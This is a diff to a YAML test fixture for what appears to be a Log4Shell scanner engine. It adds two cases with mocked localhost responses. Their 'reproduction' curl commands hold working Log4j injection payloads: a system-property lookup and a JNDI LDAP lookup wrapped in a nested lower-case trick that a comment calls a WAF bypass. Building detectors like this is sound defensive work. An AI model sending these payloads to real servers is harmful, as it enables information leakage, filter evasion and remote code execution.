@@ -6,6 +6,34 @@ class: Log4ShellEngine
 engine: log4shell
 
 cases:
+  - id: log4shell_env_lookup_resolved
+    method: check
+    expect: positive
+    url: http://127.0.0.1:8080/search?q=x
+    param: q
+    parsed_query: "q=x"
+    normal_resp: [200, "ok", {}]
+    responses:
+      /search:
+        status: 200
+        body: "user.name=root os.name=Linux search results"
+    evidence_contains: "JNDI"
+    reproduction: "curl -sS --get 'http://127.0.0.1:8080/search' --data-urlencode 'q=${sys:user.name}/${sys:os.name}'  # 服务端解析系统属性 Lookup"
+
+  - id: log4shell_nested_lower_lookup
+    method: check
+    expect: positive
+    url: http://127.0.0.1:8080/search?q=x
+    param: q
+    parsed_query: "q=x"
+    normal_resp: [200, "ok", {}]
+    responses:
+      /search:
+        status: 200
+        body: "user.name=admin os.name=Windows search results"
+    evidence_contains: "JNDI"
+    reproduction: "curl -sS --get 'http://127.0.0.1:8080/search' --data-urlencode 'q=${${lower:j}ndi:ldap://127.0.0.1:1389/x}'  # 嵌套 lower 绕过 WAF"
+
   - id: log4shell_lookup_resolved_inband
     method: check
     expect: positive
